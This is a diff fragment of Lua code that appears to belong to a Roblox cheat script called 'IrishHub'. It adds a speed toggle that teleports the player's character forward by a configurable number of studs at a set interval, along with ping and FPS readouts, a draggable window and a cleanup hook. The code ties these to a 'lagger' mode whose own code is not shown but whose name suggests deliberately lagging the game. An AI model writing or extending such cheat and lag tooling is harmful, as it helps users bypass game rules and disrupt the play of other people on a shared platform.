+SpeedHit.AutoButtonColor = false
+SpeedHit.Active = true
+SpeedHit.ZIndex = 6
+SpeedHit.Parent = SpeedTrack
+
+local function speedVisualOn()
+    SpeedTrack.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+    SpeedFill.BackgroundColor3 = Color3.fromRGB(30, 200, 80)
+    SpeedFill:TweenSize(UDim2.new(1, 0, 1, 0), "Out", "Quad", 0.15, true)
+    SpeedKnob:TweenPosition(UDim2.new(0, KnobPad + KnobTravel, 0.5, -KnobSize / 2), "Out", "Quad", 0.15, true)
+    SpeedKnob.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+    SpeedKnobStroke.Color = Color3.fromRGB(30, 200, 80)
+end
+
+local function speedVisualOff()
+    SpeedTrack.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    SpeedFill.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+    SpeedFill:TweenSize(UDim2.new(0, 0, 1, 0), "Out", "Quad", 0.15, true)
+    SpeedKnob:TweenPosition(UDim2.new(0, KnobPad, 0.5, -KnobSize / 2), "Out", "Quad", 0.15, true)
+    SpeedKnob.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+    SpeedKnobStroke.Color = Color3.fromRGB(20, 110, 45)
+end
+
+local function setSpeed(state)
+    speedEnabled = state
+    if state then speedVisualOn() else speedVisualOff() end
+    saveData()
+end
+
+track(SpeedHit.MouseButton1Click:Connect(function() setSpeed(not speedEnabled) end))
+
+local SpeedSettingsRow = Instance.new("Frame")
+SpeedSettingsRow.Size = UDim2.new(1, -24, 0, 32)
+SpeedSettingsRow.Position = UDim2.new(0, 12, 0, 270)
+SpeedSettingsRow.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+SpeedSettingsRow.BackgroundTransparency = 0.4
+SpeedSettingsRow.BorderSizePixel = 0
+SpeedSettingsRow.ZIndex = 2
+SpeedSettingsRow.Parent = MainFrame
+corner(8, SpeedSettingsRow)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, SpeedSettingsRow)
+
+local StudsLabel = Instance.new("TextLabel")
+StudsLabel.Size = UDim2.new(0, 40, 1, 0)
+StudsLabel.Position = UDim2.new(0, 10, 0, 0)
+StudsLabel.BackgroundTransparency = 1
+StudsLabel.Text = "Studs"
+StudsLabel.Font = Enum.Font.GothamBold
+StudsLabel.TextSize = 11
+StudsLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+StudsLabel.TextXAlignment = Enum.TextXAlignment.Left
+StudsLabel.ZIndex = 3
+StudsLabel.Parent = SpeedSettingsRow
+
+local StudsBox = Instance.new("TextBox")
+StudsBox.Size = UDim2.new(0, 50, 0, 22)
+StudsBox.Position = UDim2.new(0, 52, 0.5, -11)
+StudsBox.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+StudsBox.BorderSizePixel = 0
+StudsBox.Text = tostring(speedStuds)
+StudsBox.Font = Enum.Font.GothamBold
+StudsBox.TextSize = 11
+StudsBox.TextColor3 = Color3.fromRGB(240, 240, 240)
+StudsBox.ClearTextOnFocus = false
+StudsBox.ZIndex = 3
+StudsBox.Parent = SpeedSettingsRow
+corner(5, StudsBox)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.4, StudsBox)
+
+local IntervalLabel = Instance.new("TextLabel")
+IntervalLabel.Size = UDim2.new(0, 50, 1, 0)
+IntervalLabel.Position = UDim2.new(0.5, 0, 0, 0)
+IntervalLabel.BackgroundTransparency = 1
+IntervalLabel.Text = "Interval"
+IntervalLabel.Font = Enum.Font.GothamBold
+IntervalLabel.TextSize = 11
+IntervalLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+IntervalLabel.TextXAlignment = Enum.TextXAlignment.Left
+IntervalLabel.ZIndex = 3
+IntervalLabel.Parent = SpeedSettingsRow
+
+local IntervalBox = Instance.new("TextBox")
+IntervalBox.Size = UDim2.new(0, 50, 0, 22)
+IntervalBox.Position = UDim2.new(0.5, 52, 0.5, -11)
+IntervalBox.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+IntervalBox.BorderSizePixel = 0
+IntervalBox.Text = tostring(speedInterval)
+IntervalBox.Font = Enum.Font.GothamBold
+IntervalBox.TextSize = 11
+IntervalBox.TextColor3 = Color3.fromRGB(240, 240, 240)
+IntervalBox.ClearTextOnFocus = false
+IntervalBox.ZIndex = 3
+IntervalBox.Parent = SpeedSettingsRow
+corner(5, IntervalBox)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.4, IntervalBox)
+
+track(StudsBox.FocusLost:Connect(function()
+    local n = tonumber(StudsBox.Text)
+    if n then speedStuds = math.clamp(n, 1, 500) end
+    StudsBox.Text = tostring(speedStuds)
+    saveData()
+end))
+
+track(IntervalBox.FocusLost:Connect(function()
+    local n = tonumber(IntervalBox.Text)
+    if n then speedInterval = math.clamp(n, 0.01, 5) end
+    IntervalBox.Text = tostring(speedInterval)
+    saveData()
+end))
+
+local speedElapsed = 0
+
+track(RunService.Heartbeat:Connect(function(dt)
+    if not laggerActive then return end
+    if not speedEnabled then return end
+    speedElapsed += dt
+    if speedElapsed < speedInterval then return end
+    speedElapsed = 0
+    local Character = LocalPlayer.Character
+    local Humanoid = Character and Character:FindFirstChildOfClass("Humanoid")
+    local Root = Character and Character:FindFirstChild("HumanoidRootPart")
+    if not Humanoid or not Root then return end
+    local Direction = Humanoid.MoveDirection
+    if Direction.Magnitude > 0 then
+        Root.CFrame += Direction * speedStuds
+    end
+end))
+
+task.spawn(function()
+    while pingRunning do
+        task.wait(1)
+        if not pingRunning then break end
+        local ok, ping = pcall(function()
+            return Stats.Network.ServerStatsItem["Data Ping"]:GetValue()
+        end)
+        if ok and ping then
+            PingLabel.Text = "Ping: " .. tostring(math.floor(ping)) .. "ms"
+        end
+    end
+end)
+
+local fpsCounter = 0
+local fpsTime = 0
+
+track(RunService.Heartbeat:Connect(function(dt)
+    if laggerActive then
+        local elapsed = math.floor(os.clock() - startTime)
+        TimerLabel.Text = string.format("%02d:%02d", math.floor(elapsed / 60), elapsed % 60)
+    else
+        TimerLabel.Text = "00:00"
+    end
+    fpsCounter += 1
+    fpsTime += dt
+    if fpsTime >= 0.5 then
+        FpsLabel.Text = "FPS: " .. tostring(math.floor(fpsCounter / fpsTime + 0.5))
+        fpsCounter = 0
+        fpsTime = 0
+    end
+end))
+
+track(HeaderFrame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        uiDragging = true
+        uiDragStart = input.Position
+        uiStartPos = MainFrame.Position
+    end
+end))
+
+track(UserInputService.InputChanged:Connect(function(input)
+    if uiDragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = input.Position - uiDragStart
+        MainFrame.Position = UDim2.new(
+            uiStartPos.X.Scale, uiStartPos.X.Offset + delta.X,
+            uiStartPos.Y.Scale, uiStartPos.Y.Offset + delta.Y
+        )
+    end
+end))
+
+track(UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        uiDragging = false
+    end
+end))
+
+GuiScale.Scale = guiSize
+updateSizeLabel()
+refreshTabs()
+if toggleState then visualOn() startLagging() else visualOff() end
+applyStatusVisual()
+if keybind then KeybindBtn.Text = keybind.Name end
+if speedEnabled then speedVisualOn() else speedVisualOff() end
+CustomIntensityBox.Text = tostring(customIntensity)
+
+_G.__IrishHubCleanup = function()
+    pingRunning = false
+    stopLagging()
+    for _, conn in ipairs(connections) do
+        pcall(function() conn:Disconnect() end)
+    end
+    connections = {}
+    if ScreenGui then pcall(function() ScreenGui:Destroy() end) end
+end
